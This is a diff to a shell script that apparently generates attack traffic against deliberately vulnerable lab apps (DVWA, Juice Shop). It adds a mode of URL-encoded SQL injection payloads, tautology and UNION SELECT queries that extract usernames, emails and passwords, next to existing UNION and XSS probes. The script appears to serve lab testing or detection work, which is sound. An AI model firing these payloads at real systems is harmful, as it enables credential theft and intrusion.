@@ -29,6 +29,12 @@ case "$mode" in
   sqli_union)
     get "/product?id=1%20UNION%20SELECT%20username,password%20FROM%20users--"
     get "/search?q=%27%20UNION%20SELECT%20NULL--" ;;
+  sql_injection)
+    # Targeted SQLi on the endpoints DVWA and Juice Shop actually expose, so the
+    # probe lands on a real vulnerable parameter rather than a generic guess.
+    get "/vulnerabilities/sqli/?id=1%27%20OR%20%271%27%3D%271&Submit=Submit"
+    get "/vulnerabilities/sqli/?id=1%27%20UNION%20SELECT%20user,password%20FROM%20users--%20-&Submit=Submit"
+    get "/rest/products/search?q=apple%27))%20UNION%20SELECT%20id,email,password,NULL,NULL,NULL,NULL,NULL,NULL%20FROM%20Users--" ;;
   xss_reflected)
     get "/search?q=%3Cscript%3Ealert(1)%3C/script%3E" ;;
   xss_stored)
